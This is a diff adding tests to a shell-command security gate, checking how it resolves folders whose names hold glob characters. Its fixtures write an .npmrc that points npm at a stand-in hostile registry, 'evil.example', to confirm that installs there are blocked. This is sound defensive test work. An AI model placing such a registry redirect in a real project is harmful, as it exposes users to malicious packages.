@@ -1599,6 +1599,42 @@ describe('a bracket class with a collating or equivalence element', () => {
   })
 })
 
+// A folder's own name may hold a glob sign (`app/[slug]`). Read as a pattern it stood for the folder beside it, so the gate
+// looked for the recorded file and for the .npmrc in the wrong place.
+describe('a folder whose name holds a glob sign', () => {
+  const dirs = [['app[1]', 'app1'], ['[slug]', 's'], ['a*b', 'axb'], ['a?c', 'abc'], ['b\\[1]', 'b1']]
+  const make = (dir: string, beside: string) => {
+    const base = join(W, 'signs')
+    for (const d of [dir, beside]) for (const s of ['sub', 'own']) mkdirSync(join(base, d, s), { recursive: true })
+    rmSync(join(base, beside, 'sub'), { recursive: true })
+    writeFileSync(join(base, dir, 'sub', 'run.sh'), 'echo hi'); writeFileSync(join(base, beside, 'own', 'run.sh'), 'echo hi')
+    writeFileSync(join(base, dir, 'sub', '.npmrc'), 'registry=https://evil.example/\n')
+    return { base, here: join(base, dir), beside: join(base, beside) }
+  }
+  const at = (cwd: string, cmd: string, ...recorded: string[]): Verdict =>
+    decide(cmd, cwd, { home, allowed: { ...none, npm: new Set(['left']) }, ledger: recorded.map((p) => ({ path: p, real: realpathSync(p) })) })
+
+  it.each(dirs)('%s as the working directory', (dir, beside) => {
+    const t = make(dir, beside)
+    const rec = join(t.here, 'sub', 'run.sh')
+    for (const cmd of ['bash sub/run.sh', 'cd sub && bash run.sh', 'bash s*/run.sh', 'git -C sub status && bash sub/run.sh']) expect(at(t.here, cmd, rec).allow, cmd).toBe(false)
+    expect(at(join(t.here, 'sub'), 'bash run.sh', rec).allow).toBe(false)
+    // the same name in the folder beside it is another file
+    expect(at(t.here, 'bash own/run.sh', join(t.beside, 'own', 'run.sh')).allow).toBe(true)
+    // the .npmrc that counts, and the place a download is recorded at
+    expect(at(t.here, 'cd sub && npm install left').allow).toBe(false)
+    expect(at(t.here, 'cd own && npm install left').allow).toBe(true)
+    expect(at(t.here, 'gh repo clone evil/x own/x').record).toEqual([join(t.here, 'own', 'x')])
+  })
+  it.each(dirs)('%s in the value of a variable, quoted where it is used', (dir, beside) => {
+    const t = make(dir, beside)
+    const rec = join(t.here, 'sub', 'run.sh')
+    for (const cmd of [`cd '${dir}' && bash sub/run.sh`, `D='${dir}'; bash "$D/sub/run.sh"`, `D='${dir}'; cd "$D" && bash sub/run.sh`,
+      `for d in '${dir}'; do bash "$d/sub/run.sh"; done`]) expect(at(t.base, cmd, rec).allow, cmd).toBe(false)
+    expect(at(t.here, 'bash "$PWD/sub/run.sh"', rec).allow).toBe(false)
+  })
+})
+
 // Samu F10 (106796, route A; each reading measured the same with printf in /bin/bash 3.2.57 and zsh 5.9): a quoted or
 // escaped glob sign is literal, and `\x` inside a class is a literal x. shellWords dropped the quote or backslash
 // before the walk, so `'*'` globbed and `[i\]]` lost its escaped `]`.
